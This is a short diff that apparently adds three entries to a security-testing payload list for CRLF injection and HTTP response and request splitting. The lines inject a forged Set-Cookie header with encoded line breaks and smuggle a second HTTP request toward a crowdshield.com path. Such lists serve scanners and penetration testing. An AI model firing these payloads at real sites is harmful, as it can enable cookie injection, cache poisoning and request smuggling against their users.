@@ -1,0 +1,3 @@
+INJECTX%0d%0aSet-Cookie:INJECTX123;%0d%0a
+INJECTX%0aSet-Cookie:INJECTX123;%0a
+INJECTX\u{0120}HTTP/1.1\u{010D}\u{010A}Host:\u{0120}crowdshield.com\u{010D}\u{010A}\u{010D}\u{010A}GET\u{0120}/.injectx/r.php?http_split
